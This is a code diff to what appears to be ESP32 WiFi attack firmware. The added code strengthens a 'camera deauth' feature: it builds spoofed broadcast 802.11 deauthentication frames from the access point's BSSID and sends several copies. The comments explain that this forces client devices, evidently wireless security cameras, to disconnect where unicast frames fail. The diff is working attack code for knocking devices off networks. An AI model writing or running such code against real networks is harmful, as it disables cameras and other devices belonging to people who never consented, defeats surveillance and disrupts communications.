@@ -11455,6 +11455,21 @@ void WiFiScan::sendCameraDeauthFrame(WiFiCameraDetector::DeauthLink& link) {
         link.txFailed++;
       }
     }
+    // Broadcast deauth on the AP -- the same vector stock/targeted deauth use.
+    // Many client devices ignore a spoofed unicast deauth but honour the AP
+    // broadcast, so a unicast-only burst transmits plenty yet drops nothing.
+    memset(deauth_frame_default + 4, 0xFF, 6);
+    memcpy(deauth_frame_default + 10, link.bssid, 6);
+    memcpy(deauth_frame_default + 16, link.bssid, 6);
+    for (uint8_t copy = 0; copy < 3; copy++) {
+      if (esp_wifi_80211_tx(WIFI_IF_AP, deauth_frame_default,
+                            sizeof(deauth_frame_default), false) == ESP_OK) {
+        link.txSuccess++;
+        packets_sent++;
+      } else {
+        link.txFailed++;
+      }
+    }
   }
 }
 
@@ -11586,7 +11601,8 @@ void WiFiScan::drawCameraDeauthStatus() {
     display_obj.tft.setTextDatum(TL_DATUM);
     display_obj.tft.setTextColor(TFT_WHITE, TFT_BLACK);
     display_obj.tft.drawString(String("CAM ") + camera, 2, 36, 1);
-    display_obj.tft.drawString(String("AP  ") + bssid, 2, 50, 1);
+    display_obj.tft.drawString(String("AP  ") +
+        (link.ssid[0] ? String(link.ssid) : String(bssid)), 2, 50, 1);
     display_obj.tft.drawString(String("CH ") + link.channel +
         ((link.destination[0] & 0x01) ? "  AP broadcast" : "  client link"), 2, 64, 1);
     display_obj.tft.drawString(String("Link OK:") + link.txSuccess + " F:" + link.txFailed, 2, 78, 1);
